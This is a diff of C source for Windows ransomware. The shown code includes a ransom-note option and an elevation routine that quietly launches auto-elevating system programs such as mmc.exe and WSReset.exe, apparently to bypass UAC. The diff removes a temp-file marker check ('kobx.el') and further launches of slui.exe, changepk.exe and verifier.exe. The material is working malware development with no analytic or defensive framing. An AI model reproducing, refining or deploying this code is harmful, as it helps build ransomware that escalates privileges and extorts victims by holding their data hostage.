@@ -841,8 +841,6 @@ void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
       if (!_is_elevated()) {
-          WCHAR mk[MAX_PATH]; mk[0] = 0;
-          if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); DeleteFileW(mk); } else mk[0] = 0;
           WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
           WCHAR args[1024]; args[0] = 0;
           for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
@@ -860,27 +858,9 @@ void entry() {
           { STARTUPINFOW s4; ZeroMemory(&s4, sizeof(s4)); s4.cb = sizeof(s4); PROCESS_INFORMATION p4;
             WCHAR c4[32]; lstrcpyW(c4, L"mmc.exe");
             if (CreateProcessW(0, c4, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s4, &p4)) { CloseHandle(p4.hThread); CloseHandle(p4.hProcess); } }
-          { BOOL got = FALSE;
-            for (int t = 0; mk[0] && t < 30 && !got; t++) {
-                if (GetFileAttributesW(mk) != INVALID_FILE_ATTRIBUTES) got = TRUE;
-                else Sleep(100);
-            }
-            if (got) DeleteFileW(mk);
-            if (!got) {
-          { STARTUPINFOW s5; ZeroMemory(&s5, sizeof(s5)); s5.cb = sizeof(s5); PROCESS_INFORMATION p5;
-            WCHAR c5[32]; lstrcpyW(c5, L"slui.exe");
-            if (CreateProcessW(0, c5, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s5, &p5)) { CloseHandle(p5.hThread); CloseHandle(p5.hProcess); } }
           { STARTUPINFOW s6; ZeroMemory(&s6, sizeof(s6)); s6.cb = sizeof(s6); PROCESS_INFORMATION p6;
             WCHAR c6[32]; lstrcpyW(c6, L"WSReset.exe");
             if (CreateProcessW(0, c6, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s6, &p6)) { CloseHandle(p6.hThread); CloseHandle(p6.hProcess); } }
-          { STARTUPINFOW s7; ZeroMemory(&s7, sizeof(s7)); s7.cb = sizeof(s7); PROCESS_INFORMATION p7;
-            WCHAR c7[32]; lstrcpyW(c7, L"changepk.exe");
-            if (CreateProcessW(0, c7, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s7, &p7)) { CloseHandle(p7.hThread); CloseHandle(p7.hProcess); } }
-          { STARTUPINFOW s8; ZeroMemory(&s8, sizeof(s8)); s8.cb = sizeof(s8); PROCESS_INFORMATION p8;
-            WCHAR c8[32]; lstrcpyW(c8, L"verifier.exe");
-            if (CreateProcessW(0, c8, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &s8, &p8)) { CloseHandle(p8.hThread); CloseHandle(p8.hProcess); } }
-            }
-          }
           ExitProcess(0);
       }
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
